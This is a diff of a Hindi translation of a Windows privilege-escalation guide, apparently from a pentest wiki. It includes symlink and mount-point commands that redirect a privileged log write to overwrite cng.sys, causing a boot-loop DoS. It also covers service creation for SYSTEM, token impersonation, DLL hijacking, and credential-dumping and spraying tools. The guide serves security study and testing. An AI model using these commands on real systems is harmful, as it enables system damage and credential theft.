-2. बिना admin के path redirect करें:
+**उदाहरण शृंखला**
+1. विशेषाधिकार प्राप्त लॉग का गंतव्य जानने के लिए कॉन्फ़िगरेशन पढ़ें, जैसे `SMSLogFile=C:\users\iconics_user\AppData\Local\Temp\logs\log.txt` `C:\ProgramData\ICONICS\IcoSetup64.ini` में।
+2. बिना एडमिन अधिकारों के पथ को रीडायरेक्ट करें:
 ```cmd
 mkdir C:\users\iconics_user\AppData\Local\Temp\logs
 CreateMountPoint C:\users\iconics_user\AppData\Local\Temp\logs \RPC Control
 CreateSymlink "\\RPC Control\\log.txt" "\\??\\C:\\Windows\\System32\\cng.sys"
 ```
-3. विशेषाधिकार-प्राप्त component के log लिखने की प्रतीक्षा करें (जैसे, admin से "send test SMS" करवाएँ)। अब write `C:\Windows\System32\cng.sys` में होगा।
-4. overwritten target का निरीक्षण करें (hex/PE parser) और corruption की पुष्टि करें; reboot करने पर Windows को tampered driver path लोड करना पड़ता है → **boot loop DoS**। यह किसी भी ऐसी protected file पर भी लागू होता है जिसे कोई privileged service write करने के लिए खोलेगी।
+3. विशेषाधिकार प्राप्त घटक द्वारा लॉग लिखने की प्रतीक्षा करें (उदा., एडमिन "टेस्ट SMS भेजें" ट्रिगर करता है)। अब लेखन `C:\Windows\System32\cng.sys` में होगा।
+4. ओवरराइट किए गए लक्ष्य का निरीक्षण करें (हेक्स/PE पार्सर) और भ्रष्टाचार की पुष्टि करें; रीबूट करने पर Windows छेड़े गए ड्राइवर पथ को लोड करता है → **बूट लूप DoS**। यह किसी भी ऐसी संरक्षित फ़ाइल पर भी लागू होता है जिसे कोई विशेषाधिकार प्राप्त सेवा लिखने के लिए खोलेगी।
 
-> `cng.sys` सामान्यतः `C:\Windows\System32\drivers\cng.sys` से load होता है, लेकिन अगर `C:\Windows\System32\cng.sys` में उसकी copy मौजूद हो, तो उसे पहले आज़माया जा सकता है; इससे corrupt data के लिए यह एक भरोसेमंद DoS sink बन जाता है।
+> आमतौर पर `cng.sys` को `C:\Windows\System32\drivers\cng.sys` से लोड किया जाता है, लेकिन यदि `C:\Windows\System32\cng.sys` में उसकी एक प्रति मौजूद हो, तो पहले उसे आज़माया जा सकता है, जिससे वह दूषित डेटा के लिए एक भरोसेमंद DoS लक्ष्य बन जाती है।
 
 
 
-## **High Integrity से System तक**
+## <span class="translation-source-anchor" id="from-high-integrity-to-system"></span>**High Integrity से System तक**
 
-### **नई service**
+### <span class="translation-source-anchor" id="new-service"></span>**नई सेवा**
 
-अगर आप पहले से किसी High Integrity process में चल रहे हैं, तो **SYSTEM तक पहुँचने का रास्ता** आसान हो सकता है—बस एक नई service **बनाकर और execute करके**:
+यदि आप पहले से ही High Integrity प्रक्रिया में चल रहे हैं, तो **SYSTEM तक पहुँचने का रास्ता** आसान हो सकता है—बस **नई सेवा बनाएँ और चलाएँ**:
 
 ```
 sc create newservicename binPath= "C:\windows\system32\notepad.exe"
@@ -2549,89 +2552,89 @@ sc start newservicename
 ```
 
 > [!TIP]
-> Service binary बनाते समय सुनिश्चित करें कि वह एक valid service हो या binary आवश्यक actions तेज़ी से करे, क्योंकि valid service न होने पर उसे 20s में बंद कर दिया जाएगा।
+> सेवा बाइनरी बनाते समय सुनिश्चित करें कि वह एक मान्य सेवा हो या बाइनरी आवश्यक कार्रवाइयाँ तेज़ी से करे, क्योंकि यदि वह मान्य सेवा नहीं है तो 20 सेकंड में उसे समाप्त कर दिया जाएगा।
 
 ### AlwaysInstallElevated
 
-High Integrity process से आप **AlwaysInstallElevated registry entries enable करने** और _.msi_ wrapper का उपयोग करके reverse shell **install करने** की कोशिश कर सकते हैं।\
-[इसमें शामिल registry keys और _.msi_ package install करने के तरीके के बारे में अधिक जानकारी यहाँ है।](#alwaysinstallelevated)
+High Integrity प्रक्रिया से आप **AlwaysInstallElevated रजिस्ट्री प्रविष्टियाँ सक्षम** करने और _**.msi**_ रैपर का उपयोग करके रिवर्स शेल **इंस्टॉल** करने की कोशिश कर सकते हैं।\
+[इसमें शामिल रजिस्ट्री कुंजियों और _.msi_ पैकेज इंस्टॉल करने के तरीके के बारे में अधिक जानकारी यहाँ उपलब्ध है।](#alwaysinstallelevated)
 
-### High + SeImpersonate privilege to System
+### <span class="translation-source-anchor" id="high--seimpersonate-privilege-to-system"></span>High + SeImpersonate विशेषाधिकार से System तक
 
-**आप** [**code यहाँ पा सकते हैं**](seimpersonate-from-high-to-system.md)**।**
+**आप** [**कोड यहाँ पा सकते हैं**](seimpersonate-from-high-to-system.md)**।**
 
-### SeDebug + SeImpersonate से Full Token privileges तक
+### <span class="translation-source-anchor" id="from-sedebug--seimpersonate-to-full-token-privileges"></span>SeDebug + SeImpersonate से पूर्ण टोकन विशेषाधिकारों तक
 
-अगर आपके पास वे token privileges हैं (संभवतः आपको ये पहले से High Integrity process में मिलेंगे), तो आप SeDebug privilege से **लगभग किसी भी process** (protected processes को छोड़कर) को **open** कर सकेंगे, उस process का **token copy** कर सकेंगे और उस token के साथ **कोई भी process बना** सकेंगे।\
-इस technique में आमतौर पर **सभी token privileges वाले SYSTEM के रूप में चल रहे किसी भी process को चुना जाता है** (_हाँ, आपको ऐसे SYSTEM processes मिल सकते हैं जिनके पास सभी token privileges न हों_)।\
-**आपको** [**यहाँ प्रस्तावित technique को execute करने वाले code का एक**](sedebug-+-seimpersonate-copy-token.md) **उदाहरण मिल सकता है।**
+यदि आपके पास ये टोकन विशेषाधिकार हैं (संभवतः आपको ये पहले से ही High Integrity प्रक्रिया में मिलेंगे), तो SeDebug विशेषाधिकार के साथ आप **लगभग किसी भी प्रक्रिया को खोल** पाएँगे (संरक्षित प्रक्रियाओं को छोड़कर), प्रक्रिया का **टोकन कॉपी** कर पाएँगे और उस टोकन के साथ **कोई भी प्रक्रिया बना** पाएँगे।\
+इस तकनीक का उपयोग करते समय आम तौर पर **सभी टोकन विशेषाधिकारों के साथ SYSTEM के रूप में चल रही कोई प्रक्रिया चुनी जाती है** (_हाँ, आपको SYSTEM प्रक्रियाएँ ऐसी भी मिल सकती हैं जिनके पास सभी टोकन विशेषाधिकार नहीं होते_)।\
+**आप पा सकते हैं** [**यहाँ प्रस्तावित तकनीक को निष्पादित करने वाले कोड का एक उदाहरण**](sedebug-+-seimpersonate-copy-token.md)**।**
 
-### **Named Pipes**
+### <span class="translation-source-anchor" id="named-pipes"></span>**नामित पाइप**
 
-इस technique का इस्तेमाल meterpreter `getsystem` में escalate करने के लिए करता है। इसमें **एक pipe बनाना और फिर उस pipe पर लिखने के लिए service बनाना/उसका दुरुपयोग करना** शामिल है। इसके बाद, **`SeImpersonate`** privilege का उपयोग करके pipe बनाने वाला **server**, pipe client (service) के **token को impersonate** कर पाएगा और SYSTEM privileges प्राप्त कर सकेगा।\
-अगर आप [**name pipes के बारे में और जानना चाहते हैं, तो इसे पढ़ें**](#named-pipe-client-impersonation)।\
-अगर आप [**name pipes का उपयोग करके high integrity से System तक जाने का उदाहरण पढ़ना चाहते हैं, तो इसे पढ़ें**](from-high-integrity-to-system-with-name-pipes.md)।
+इस तकनीक का उपयोग meterpreter, `getsystem` में विशेषाधिकार बढ़ाने के लिए करता है। इस तकनीक में **एक पाइप बनाना और फिर उस पाइप में लिखने के लिए किसी सेवा को बनाना/उसका दुरुपयोग करना** शामिल है। इसके बाद, **सर्वर** , जिसने **`SeImpersonate`** विशेषाधिकार का उपयोग करके पाइप बनाया था, पाइप के क्लाइंट (सेवा) के **टोकन का प्रतिरूपण** कर सकेगा और SYSTEM विशेषाधिकार प्राप्त करेगा।\
+यदि आप [**नामित पाइप के बारे में और जानना चाहते हैं, तो इसे पढ़ें**](#named-pipe-client-impersonation)।\
+यदि आप [**नामित पाइप का उपयोग करके उच्च इंटिग्रिटी से System तक पहुँचने का उदाहरण पढ़ना चाहते हैं, तो इसे पढ़ें**](from-high-integrity-to-system-with-name-pipes.md)।
 
-### Dll Hijacking
+### <span class="translation-source-anchor" id="dll-hijacking"></span>DLL हाइजैकिंग
 
-अगर आप **SYSTEM के रूप में चल रहे किसी process द्वारा load की जा रही dll को hijack** कर पाते हैं, तो आप उन permissions के साथ arbitrary code execute कर सकेंगे। इसलिए Dll Hijacking इस तरह के privilege escalation के लिए भी उपयोगी है। इसके अलावा, इसे **High Integrity process से करना कहीं ज़्यादा आसान** है, क्योंकि उसके पास dlls load करने के लिए उपयोग किए जाने वाले folders पर **write permissions** होंगी।\
-**आप** [**Dll hijacking के बारे में यहाँ और जान सकते हैं**](dll-hijacking/index.html)**।**
+यदि आप **किसी DLL को हाइजैक** करने में सफल होते हैं, जिसे **प्रोसेस** **लोड** कर रहा है और जो **SYSTEM** के रूप में चल रहा है, तो आप उन अनुमतियों के साथ मनमाना कोड चला सकेंगे। इसलिए DLL हाइजैकिंग इस तरह के विशेषाधिकार-वृद्धि के लिए भी उपयोगी है। इसके अलावा, इसे **उच्च इंटिग्रिटी वाली प्रोसेस से करना कहीं अधिक आसान** है, क्योंकि उसे DLL लोड करने के लिए उपयोग किए जाने वाले फ़ोल्डरों पर **लिखने की अनुमति** होगी।\
+**आप** [**DLL हाइजैकिंग के बारे में यहाँ और जान सकते हैं**](dll-hijacking/index.html)**।**
 
-### **Administrator या Network Service से System तक**
+### <span class="translation-source-anchor" id="from-administrator-or-network-service-to-system"></span>**Administrator या Network Service से System तक**
 
 - [https://github.com/sailay1996/RpcSsImpersonator](https://github.com/sailay1996/RpcSsImpersonator)
 - [https://decoder.cloud/2020/05/04/from-network-service-to-system/](https://decoder.cloud/2020/05/04/from-network-service-to-system/)
 - [https://github.com/decoder-it/NetworkServiceExploit](https://github.com/decoder-it/NetworkServiceExploit)
 
-### LOCAL SERVICE या NETWORK SERVICE से full privs तक
+### <span class="translation-source-anchor" id="from-local-service-or-network-service-to-full-privs"></span>LOCAL SERVICE या NETWORK SERVICE से पूर्ण विशेषाधिकारों तक
 
 **पढ़ें:** [**https://github.com/itm4n/FullPowers**](https://github.com/itm4n/FullPowers)
 
-## अधिक सहायता
+## <span class="translation-source-anchor" id="more-help"></span>और सहायता
 
-[Static impacket binaries](https://github.com/ropnop/impacket_static_binaries)
+[स्थिर impacket बाइनरी](https://github.com/ropnop/impacket_static_binaries)
 
-## उपयोगी tools
+## <span class="translation-source-anchor" id="useful-tools"></span>उपयोगी टूल
 
-**Windows local privilege escalation vectors खोजने के लिए सबसे अच्छा tool:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
+**विंडोज़ पर स्थानीय विशेषाधिकार-वृद्धि के संभावित रास्ते खोजने का सबसे अच्छा टूल:** [**WinPEAS**](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)
 
 **PS**
 
 [**PrivescCheck**](https://github.com/itm4n/PrivescCheck)\
-[**PowerSploit-Privesc(PowerUP)**](https://github.com/PowerShellMafia/PowerSploit) **-- misconfigurations और sensitive files जाँचें (**[**यहाँ देखें**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**)। Detected.**\
-[**JAWS**](https://github.com/411Hall/JAWS) **-- कुछ संभावित misconfigurations जाँचें और जानकारी जुटाएँ (**[**यहाँ देखें**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**)।**\
-[**privesc** ](https://github.com/enjoiz/Privesc)**-- misconfigurations जाँचें**\
-[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) **-- यह PuTTY, WinSCP, SuperPuTTY, FileZilla और RDP की saved session जानकारी निकालता है। Local पर -Thorough का उपयोग करें।**\
-[**Invoke-WCMDump**](https://github.com/peewpw/Invoke-WCMDump) **-- Credential Manager से credentials निकालता है। Detected.**\
-[**DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray) **-- जुटाए गए passwords को domain में spray करें**\
-[**Inveigh**](https://github.com/Kevin-Robertson/Inveigh) **-- Inveigh एक PowerShell ADIDNS/LLMNR/mDNS spoofer और man-in-the-middle tool है।**\
-[**WindowsEnum**](https://github.com/absolomb/WindowsEnum/blob/master/WindowsEnum.ps1) **-- बुनियादी privesc Windows enumeration**\
-[~~**Sherlock**~~](https://github.com/rasta-mouse/Sherlock) **~~**~~ -- ज्ञात privesc vulnerabilities खोजें (Watson के लिए DEPRECATED)\
-[~~**WINspect**~~](https://github.com/A-mIn3/WINspect) -- Local checks **(Admin rights चाहिए)**
+[**PowerSploit-Privesc(PowerUP)**](https://github.com/PowerShellMafia/PowerSploit) **-- गलत कॉन्फ़िगरेशन और संवेदनशील फ़ाइलें जाँचें (**[**यहाँ देखें**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**)। पता लगाया गया।**\
+[**JAWS**](https://github.com/411Hall/JAWS) **-- कुछ संभावित गलत कॉन्फ़िगरेशन जाँचें और जानकारी एकत्र करें (**[**यहाँ देखें**](https://github.com/carlospolop/hacktricks/blob/master/windows/windows-local-privilege-escalation/broken-reference/README.md)**)।**\
+[**privesc** ](https://github.com/enjoiz/Privesc)**-- गलत कॉन्फ़िगरेशन जाँचें**\
+[**SessionGopher**](https://github.com/Arvanaghi/SessionGopher) **-- PuTTY, WinSCP, SuperPuTTY, FileZilla और RDP के सहेजे गए सत्रों की जानकारी निकालता है। स्थानीय सिस्टम पर -Thorough का उपयोग करें।**\
+[**Invoke-WCMDump**](https://github.com/peewpw/Invoke-WCMDump) **-- Credential Manager से क्रेडेंशियल निकालता है। पता लगाया गया।**\
+[**DomainPasswordSpray**](https://github.com/dafthack/DomainPasswordSpray) **-- डोमेन में एकत्रित पासवर्ड स्प्रे करें**\
+[**Inveigh**](https://github.com/Kevin-Robertson/Inveigh) **-- Inveigh एक PowerShell ADIDNS/LLMNR/mDNS स्पूफ़र और मैन-इन-द-मिडल टूल है।**\
+[**WindowsEnum**](https://github.com/absolomb/WindowsEnum/blob/master/WindowsEnum.ps1) **-- Windows पर विशेषाधिकार-वृद्धि के लिए बुनियादी गणना**\
+[~~**Sherlock**~~](https://github.com/rasta-mouse/Sherlock) **~~**~~ -- खोजें ज्ञात विशेषाधिकार-वृद्धि कमजोरियों के लिए (Watson के लिए अप्रचलित)\
+[~~**WINspect**~~](https://github.com/A-mIn3/WINspect) -- स्थानीय जाँचें **(एडमिन अधिकार आवश्यक)**
 
 **Exe**
 
-[**Watson**](https://github.com/rasta-mouse/Watson) -- ज्ञात privesc vulnerabilities खोजें (VisualStudio का उपयोग करके compile करना होगा) ([**precompiled**](https://github.com/carlospolop/winPE/tree/master/binaries/watson))\
-[**SeatBelt**](https://github.com/GhostPack/Seatbelt) -- misconfigurations खोजने के लिए host की enumeration करता है (privesc से ज़्यादा जानकारी जुटाने वाला tool) (compile करना होगा) **(**[**precompiled**](https://github.com/carlospolop/winPE/tree/master/binaries/seatbelt)**)**\
-[**LaZagne**](https://github.com/AlessandroZ/LaZagne) **-- कई software से credentials निकालता है (github पर precompiled exe)**\
-[**SharpUP**](https://github.com/GhostPack/SharpUp) **-- PowerUp का C# में port**\
-[~~**Beroot**~~](https://github.com/AlessandroZ/BeRoot) **~~**~~ -- misconfiguration जाँचें (github पर executable precompiled है)। अनुशंसित नहीं। यह Win10 में ठीक से काम नहीं करता।\
-[~~**Windows-Privesc-Check**~~](https://github.com/pentestmonkey/windows-privesc-check) -- संभावित misconfigurations जाँचें (python से exe)। अनुशंसित नहीं। यह Win10 में ठीक से काम नहीं करता।
+[**Watson**](https://github.com/rasta-mouse/Watson) -- ज्ञात विशेषाधिकार-वृद्धि कमजोरियों को खोजता है (VisualStudio का उपयोग करके संकलित करना होगा) ([**पहले से संकलित**](https://github.com/carlospolop/winPE/tree/master/binaries/watson))\
+[**SeatBelt**](https://github.com/GhostPack/Seatbelt) -- गलत कॉन्फ़िगरेशन खोजने के लिए होस्ट की गणना करता है (विशेषाधिकार-वृद्धि की बजाय जानकारी जुटाने का अधिक टूल) (संकलित करना होगा) **(**[**पहले से संकलित**](https://github.com/carlospolop/winPE/tree/master/binaries/seatbelt)**)**\
+[**LaZagne**](https://github.com/AlessandroZ/LaZagne) **-- कई सॉफ़्टवेयर से क्रेडेंशियल निकालता है (GitHub पर पहले से संकलित exe)**\
+[**SharpUP**](https://github.com/GhostPack/SharpUp) **-- PowerUp का C# पोर्ट**\
+[~~**Beroot**~~](https://github.com/AlessandroZ/BeRoot) **~~**~~ -- गलत कॉन्फ़िगरेशन की जाँच करें (GitHub पर पहले से संकलित executable)। Win10 में यह ठीक से काम नहीं करता। इसकी अनुशंसा नहीं की जाती।\
+[~~**Windows-Privesc-Check**~~](https://github.com/pentestmonkey/windows-privesc-check) -- संभावित गलत कॉन्फ़िगरेशन की जाँच करें (Python से exe)। इसकी अनुशंसा नहीं की जाती। Win10 में यह ठीक से काम नहीं करता।
 
 **Bat**
 
-[**winPEASbat** ](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)-- इस post के आधार पर बनाया गया tool (ठीक से काम करने के लिए इसे accesschk की ज़रूरत नहीं है, लेकिन यह उसका उपयोग कर सकता है)।
+[**winPEASbat** ](https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite/tree/master/winPEAS)-- इस पोस्ट के आधार पर बनाया गया टूल (इसे ठीक से काम करने के लिए accesschk की आवश्यकता नहीं है, लेकिन यह उसका उपयोग कर सकता है)।
 
-**Local**
+**स्थानीय**
 
-[**Windows-Exploit-Suggester**](https://github.com/GDSSecurity/Windows-Exploit-Suggester) -- **systeminfo** का output पढ़ता है और काम करने वाले exploits की सलाह देता है (local python)\
-[**Windows Exploit Suggester Next Generation**](https://github.com/bitsadmin/wesng) -- **systeminfo** का output पढ़ता है और काम करने वाले exploits की सलाह देता है (local Python)
+[**Windows-Exploit-Suggester**](https://github.com/GDSSecurity/Windows-Exploit-Suggester) -- **systeminfo** का आउटपुट पढ़ता है और काम करने वाले एक्सप्लॉइट सुझाता है (स्थानीय Python)\
+[**Windows Exploit Suggester Next Generation**](https://github.com/bitsadmin/wesng) -- **systeminfo** का आउटपुट पढ़ता है और काम करने वाले एक्सप्लॉइट सुझाता है (स्थानीय Python)
 
 **Meterpreter**
 
 _multi/recon/local_exploit_suggestor_
 
-आपको .NET के सही version का उपयोग करके project compile करना होगा ([यह देखें](https://rastamouse.me/2018/09/a-lesson-in-.net-framework-versions/))। Victim host पर installed .NET version देखने के लिए आप यह कर सकते हैं:
+आपको .NET के सही संस्करण का उपयोग करके प्रोजेक्ट संकलित करना होगा ([यह देखें](https://rastamouse.me/2018/09/a-lesson-in-.net-framework-versions/))। पीड़ित होस्ट पर .NET का इंस्टॉल किया गया संस्करण देखने के लिए आप यह कर सकते हैं:
 
 ```
 C:\Windows\microsoft.net\framework\v4.0.30319\MSBuild.exe -version #Compile the code with the version given in "Build Engine version" line
@@ -2643,48 +2646,48 @@ C:\Windows\microsoft.net\framework\v4.0.30319\MSBuild.exe -version #Compile the 
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [Windows Privilege Escalation की बुनियादी बातें](http://www.fuzzysecurity.com/tutorials/16.html)
-- [2] [कमज़ोर folder permissions का फायदा उठाकर privileges बढ़ाना](http://www.greyhathacker.net/?p=738)
-- [3] [Windows Privilege Escalation - एक cheatsheet](http://it-ovid.blogspot.com/2012/02/windows-privilege-escalation.html)
-- [4] [lpeworkshop - Windows / Linux Local Privilege Escalation Workshop](https://github.com/sagishahar/lpeworkshop)
-- [5] [DerbyCon 3.0 - Windows Attacks: AT ही नया black है (Rob Fuller और Chris Gates)](https://www.youtube.com/watch?v=_8xJaaQlpBo)
-- [6] [Privilege Escalation - Windows - पूरी OSCP गाइड](https://sushant747.gitbooks.io/total-oscp-guide/privilege_escalation_windows.html)
-- [7] [Windows - Privilege Escalation - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md)
-- [8] [Windows Privilege Escalation गाइड](https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/)
-- [9] [Windows-Privilege-Escalation जाँच-सूची](https://github.com/netbiosX/Checklists/blob/master/Windows-Privilege-Escalation.md)
-- [10] [Windows-Privilege-Escalation](https://github.com/frizb/Windows-Privilege-Escalation)
-- [11] [Pentesters के लिए Windows Privilege Escalation के तरीके](https://pentest.blog/windows-privilege-escalation-methods-for-pentesters/)
-- [12] [0xdf – HTB/VulnLab JobTwo: SMTP के ज़रिए Word VBA macro phishing → hMailServer credential decryption → SYSTEM तक पहुँचने के लिए Veeam CVE-2023-27532](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
-- [13] [HTB Reaper: Format-string leak + stack BOF → VirtualAlloc ROP (RCE) और kernel token चोरी](https://0xdf.gitlab.io/2025/08/26/htb-reaper.html)
-- [14] [Check Point Research – Silver Fox का पीछा: Kernel Shadows में बिल्ली और चूहे का खेल](https://research.checkpoint.com/2025/silver-fox-apt-vulnerable-drivers/)
-- [15] [Unit 42 – SCADA System में मौजूद Privileged File System Vulnerability](https://unit42.paloaltonetworks.com/iconics-suite-cve-2025-0921/)
-- [16] [Symbolic Link Testing Tools – CreateSymlink का उपयोग](https://github.com/googleprojectzero/symboliclink-testing-tools/blob/main/CreateSymlink/CreateSymlink_readme.txt)
-- [17] [अतीत की एक कड़ी। Windows पर Symbolic Links का दुरुपयोग](https://infocon.org/cons/SyScan/SyScan%202015%20Singapore/SyScan%202015%20Singapore%20presentations/SyScan15%20James%20Forshaw%20-%20A%20Link%20to%20the%20Past.pdf)
+- [1] [Windows में विशेषाधिकार-वृद्धि की बुनियादी बातें](http://www.fuzzysecurity.com/tutorials/16.html)
+- [2] [कमज़ोर फ़ोल्डर अनुमतियों का फ़ायदा उठाकर विशेषाधिकार बढ़ाना](http://www.greyhathacker.net/?p=738)
+- [3] [Windows में विशेषाधिकार-वृद्धि - एक चीटशीट](http://it-ovid.blogspot.com/2012/02/windows-privilege-escalation.html)
+- [4] [lpeworkshop - Windows / Linux स्थानीय विशेषाधिकार वृद्धि कार्यशाला](https://github.com/sagishahar/lpeworkshop)
+- [5] [DerbyCon 3.0 - Windows हमले: AT नया ब्लैक है (Rob Fuller और Chris Gates)](https://www.youtube.com/watch?v=_8xJaaQlpBo)
+- [6] [विशेषाधिकार वृद्धि - Windows - संपूर्ण OSCP मार्गदर्शिका](https://sushant747.gitbooks.io/total-oscp-guide/privilege_escalation_windows.html)
+- [7] [Windows - विशेषाधिकार वृद्धि - PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Windows%20-%20Privilege%20Escalation.md)
+- [8] [Windows विशेषाधिकार वृद्धि मार्गदर्शिका](https://www.absolomb.com/2018-01-26-Windows-Privilege-Escalation-Guide/)
+- [9] [Windows-विशेषाधिकार-वृद्धि चेकलिस्ट](https://github.com/netbiosX/Checklists/blob/master/Windows-Privilege-Escalation.md)
+- [10] [Windows-विशेषाधिकार-वृद्धि](https://github.com/frizb/Windows-Privilege-Escalation)
+- [11] [पेनटेस्टरों के लिए Windows विशेषाधिकार वृद्धि के तरीके](https://pentest.blog/windows-privilege-escalation-methods-for-pentesters/)
+- [12] [0xdf – HTB/VulnLab JobTwo: SMTP के ज़रिए Word VBA मैक्रो फ़िशिंग → hMailServer क्रेडेंशियल डिक्रिप्शन → SYSTEM तक पहुँचने के लिए Veeam CVE-2023-27532](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
+- [13] [HTB Reaper: फ़ॉर्मैट-स्ट्रिंग लीक + स्टैक BOF → VirtualAlloc ROP (RCE) और कर्नेल टोकन की चोरी](https://0xdf.gitlab.io/2025/08/26/htb-reaper.html)
+- [14] [Check Point Research – सिल्वर फ़ॉक्स का पीछा: कर्नेल की छायाओं में बिल्ली और चूहे का खेल](https://research.checkpoint.com/2025/silver-fox-apt-vulnerable-drivers/)
+- [15] [Unit 42 – SCADA सिस्टम में मौजूद विशेषाधिकार-प्राप्त फ़ाइल सिस्टम की भेद्यता](https://unit42.paloaltonetworks.com/iconics-suite-cve-2025-0921/)
+- [16] [सिम्बॉलिक लिंक परीक्षण उपकरण – CreateSymlink का उपयोग](https://github.com/googleprojectzero/symboliclink-testing-tools/blob/main/CreateSymlink/CreateSymlink_readme.txt)
+- [17] [अतीत की एक कड़ी। Windows पर सिम्बॉलिक लिंक का दुरुपयोग](https://infocon.org/cons/SyScan/SyScan%202015%20Singapore/SyScan%202015%20Singapore%20presentations/SyScan15%20James%20Forshaw%20-%20A%20Link%20to%20the%20Past.pdf)
 - [18] [RIP RegPwn – MDSec](https://www.mdsec.co.uk/2026/03/rip-regpwn/)
-- [19] [RegPwn BOF (Cobalt Strike BOF port)](https://github.com/Flangvik/RegPwnBOF)
-- [20] [ZDI - Node.js Trust Falls: Windows पर खतरनाक Module Resolution](https://www.thezdi.com/blog/2026/4/8/nodejs-trust-falls-dangerous-module-resolution-on-windows)
-- [21] [Node.js modules: `node_modules` folders से load करना](https://nodejs.org/api/modules.html#loading-from-node_modules-folders)
+- [19] [RegPwn BOF (Cobalt Strike BOF पोर्ट)](https://github.com/Flangvik/RegPwnBOF)
+- [20] [ZDI - Node.js के भरोसे की चूक: Windows पर ख़तरनाक मॉड्यूल रिज़ॉल्यूशन](https://www.thezdi.com/blog/2026/4/8/nodejs-trust-falls-dangerous-module-resolution-on-windows)
+- [21] [Node.js मॉड्यूल: `node_modules` फ़ोल्डरों से लोड करना](https://nodejs.org/api/modules.html#loading-from-node_modules-folders)
 - [22] [npm package.json: `optionalDependencies`](https://docs.npmjs.com/cli/v11/configuring-npm/package-json#optionaldependencies)
-- [23] [Process Monitor (Procmon)](https://learn.microsoft.com/en-us/sysinternals/downloads/procmon)
-- [24] [Trail of Bits - C/C++ checklist की चुनौतियाँ, हल सहित](https://blog.trailofbits.com/2026/05/05/c/c-checklist-challenges-solved/)
-- [25] [Microsoft Learn - RtlQueryRegistryValues function](https://learn.microsoft.com/en-us/windows-hardware/drivers/ddi/wdm/nf-wdm-rtlqueryregistryvalues)
+- [23] [प्रोसेस मॉनिटर (Procmon)](https://learn.microsoft.com/en-us/sysinternals/downloads/procmon)
+- [24] [Trail of Bits - C/C++ चेकलिस्ट की चुनौतियाँ, हल सहित](https://blog.trailofbits.com/2026/05/05/c/c-checklist-challenges-solved/)
+- [25] [Microsoft Learn - RtlQueryRegistryValues फ़ंक्शन](https://learn.microsoft.com/en-us/windows-hardware/drivers/ddi/wdm/nf-wdm-rtlqueryregistryvalues)
 - [26] [PowerShell Gallery - NtObjectManager](https://www.powershellgallery.com/packages/NtObjectManager/2.0.1)
-- [27] [sec-zone - CVE-2026-36213](https://github.com/sec-zone/CVE-2026-36213)
-- [28] [sec-zone - Hijack-service-binaries](https://github.com/sec-zone/Hijack-service-binaries)
-- [29] [Microslop के साथ Pwn2Own: Windows LPE के लिए CLDFLT और DirectX Kernel Race Conditions को chain करना](https://dungnm.hashnode.dev/pwn2own-with-microslop)
-- [30] [सभी पर राज करने वाला एक I/O Ring: Windows 11 पर Full Read/Write Exploit Primitive](https://windows-internals.com/one-i-o-ring-to-rule-them-all-a-full-read-write-exploit-primitive-on-windows-11/)
-- [31] [मनमानी फ़ाइलें delete करने का दुरुपयोग करके Privilege Escalation और अन्य शानदार तरकीबें](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks)
-- [32] [thezdi/PoC - FilesystemEoPs exploit code](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs)
-- [33] [GoSecure – WSUS Attacks भाग 2: CVE-2020-1013, Windows 10 का Local Privilege Escalation 1-Day](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/)
+- [27] [सुरक्षा-ज़ोन - CVE-2026-36213](https://github.com/sec-zone/CVE-2026-36213)
+- [28] [sec-zone - सेवा बाइनरी का अपहरण](https://github.com/sec-zone/Hijack-service-binaries)
+- [29] [Pwn2Own में Microslop: Windows LPE के लिए CLDFLT और DirectX कर्नेल रेस कंडीशन्स को चेन करना](https://dungnm.hashnode.dev/pwn2own-with-microslop)
+- [30] [सब पर राज करने के लिए एक I/O Ring: Windows 11 पर पूर्ण रीड/राइट एक्सप्लॉइट प्रिमिटिव](https://windows-internals.com/one-i-o-ring-to-rule-them-all-a-full-read-write-exploit-primitive-on-windows-11/)
+- [31] [मनमाने फ़ाइल डिलीट का दुरुपयोग करके विशेषाधिकार बढ़ाना और अन्य शानदार तरकीबें](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks)
+- [32] [thezdi/PoC - FilesystemEoPs एक्सप्लॉइट कोड](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs)
+- [33] [GoSecure – WSUS हमले भाग 2: CVE-2020-1013, Windows 10 का लोकल प्रिविलेज एस्केलेशन 1-Day](https://www.gosecure.net/blog/2020/09/08/wsus-attacks-part-2-cve-2020-1013-a-windows-10-local-privilege-escalation-1-day/)
 - [34] [Windows 7: Credential Manager और Windows Vault की पड़ताल](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)
 - [35] [jas502n - CVE-2019-1388 PoC](https://github.com/jas502n/CVE-2019-1388)
-- [36] [research.nccgroup.com - Kerberos Resource Based Constrained Delegation: image बदलने से Privilege Escalation कैसे होता है](https://research.nccgroup.com/2019/08/20/kerberos-resource-based-constrained-delegation-when-an-image-change-leads-to-a-privilege-escalation)
